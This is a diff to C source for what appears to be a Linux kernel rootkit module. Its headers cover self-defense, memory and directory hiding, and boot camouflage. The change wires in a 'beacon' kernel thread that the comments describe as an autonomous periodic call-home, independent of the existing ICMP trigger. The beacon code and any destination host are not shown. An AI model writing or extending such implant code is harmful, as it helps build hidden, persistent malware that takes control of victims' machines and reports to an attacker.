@@ -19,6 +19,7 @@
 #include "include/selfdefense.h"
 #include "include/mem_hide.h"
 #include "include/hiding_notify.h"
+#include "include/beacon.h"
 #include "include/hiding_directory_def.h"
 #include "include/boot_camouflage.h"
 
@@ -261,6 +262,11 @@ static int __init nch_init(void)
 #endif
     stage = 20;
 
+    /* Beacon: autonomous periodic call-home without ICMP trigger.
+     * Non-fatal — failure here does not abort module load. */
+    beacon_init();
+    stage = 21;
+
 #ifndef CORE_MIN
     ret |= sysrq_hook_init();
     if (ret) goto fail;
@@ -283,6 +289,9 @@ fail:
     if (stage >= 21)
         sysrq_hook_exit();
 #endif
+    /* beacon kthread if started (non-fatal, stage 21) */
+    beacon_exit();
+
 #ifndef CORE_MIN
     if (stage >= 20)
         hiding_notify_exit();
@@ -372,6 +381,9 @@ static void __exit nch_exit(void)
 #ifndef CORE_MIN
     sysrq_hook_exit();
 #endif
+    /* Beacon: stop kthread first so it doesn't fire during teardown */
+    beacon_exit();
+
 #ifndef CORE_MIN
     hiding_notify_exit();
 #endif
